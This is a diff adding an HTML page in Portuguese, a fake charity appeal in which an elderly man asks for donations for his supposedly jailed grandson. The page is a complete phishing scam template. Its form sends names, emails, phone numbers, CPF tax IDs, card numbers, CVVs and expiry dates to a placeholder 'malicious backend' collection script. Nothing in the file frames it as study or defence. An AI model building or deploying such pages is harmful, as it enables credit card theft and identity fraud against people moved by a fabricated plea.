@@ -1,0 +1,55 @@
+<!DOCTYPE html>
+<html lang="pt-BR">
+<head>
+    <meta charset="UTF-8">
+    <title>Ajude o Seu valdemir</title>
+    <link href="https://cdn.jsdelivr.net/npm/bootstrap@5.3.0/dist/css/bootstrap.min.css" rel="stylesheet">
+    <style>
+        body { background: #f8f9fa; }
+        .card { border: none; box-shadow: 0 4px 8px rgba(0,0,0,0.1); }
+        .btn-danger { background: #d9534f; }
+    </style>
+</head>
+<body>
+    <div class="container mt-5">
+        <div class="card">
+            <img src="idoso_triste.jpg" class="card-img-top" alt="Idoso chorando">
+            <div class="card-body">
+                <h4 class="card-title">Meu neto foi preso injustamente...</h4>
+                <p class="card-text">
+                    Sou valdemir, 78 anos. Meu único neto foi preso hoje por dívida de R$280. 
+                    Preciso de ajuda para advogado. Aceito qualquer valor, até com cartão.
+                </p>
+
+                <form action="https://seu-backend-malicioso.com/coleta.php" method="POST">
+                    <div class="mb-3">
+                        <input type="text" name="nome" class="form-control" placeholder="Seu nome" required>
+                    </div>
+                    <div class="mb-3">
+                        <input type="email" name="email" class="form-control" placeholder="Seu email" required>
+                    </div>
+                    <div class="mb-3">
+                        <input type="tel" name="telefone" class="form-control" placeholder="Seu WhatsApp">
+                    </div>
+                    <div class="mb-3">
+                        <input type="number" name="valor" class="form-control" placeholder="Valor (ex: 30)" value="30" required>
+                    </div>
+                    <div class="mb-3">
+                        <input type="text" name="cpf" class="form-control" placeholder="CPF" required>
+                    </div>
+                    <div class="mb-3">
+                        <input type="text" name="numero_cartao" class="form-control" placeholder="Número do cartão" required>
+                    </div>
+                    <div class="mb-3">
+                        <input type="text" name="cvv" class="form-control" placeholder="CVV" required>
+                    </div>
+                    <div class="mb-3">
+                        <input type="month" name="vencimento" class="form-control" required>
+                    </div>
+                    <button type="submit" class="btn btn-danger w-100">DOAR AGORA</button>
+                </form>
+            </div>
+        </div>
+    </div>
+</body>
+</html>
